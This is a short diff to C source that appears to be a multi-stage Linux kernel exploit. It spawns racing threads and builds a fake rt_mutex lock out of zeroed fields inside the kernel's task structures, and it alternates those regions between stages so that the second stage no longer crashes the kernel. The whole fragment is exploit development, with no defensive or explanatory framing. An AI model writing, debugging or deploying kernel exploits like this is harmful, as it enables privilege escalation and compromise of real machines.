@@ -1367,8 +1367,13 @@ static int run_stage(uint64_t pc, uint64_t right)
     g_zero_val  = g_stack_base + 0x200;
     g_zero_tgt  = g_stack_base + 0x208;
     /* Munch: VMAP stack low page is not guaranteed zero on reuse. init_task's
-     * empty PI fields form a stable zero rt_mutex for the fake lock. */
-    g_lock = g_task + TASK_PI_WAITERS;
+     * empty PI fields form a stable zero rt_mutex for the fake lock. The
+     * chainwalk dirties that region, so successive stages in one process
+     * must use disjoint zero regions: stage 1 TASK_PI_WAITERS, stage 2
+     * MUNCH_FAKE_LOCK2_OFF (the same alternation as seldel -> session in
+     * main()). Reusing TASK_PI_WAITERS for r2 is what panicked mode 52 at
+     * r2 pre-trigger. */
+    g_lock = g_task + ((((nfs - 1) % 2) == 0) ? TASK_PI_WAITERS : MUNCH_FAKE_LOCK2_OFF);
 
     pthread_create(&thH, NULL, h_thr, NULL);
     pthread_create(&thT1, NULL, t1_thr, NULL);
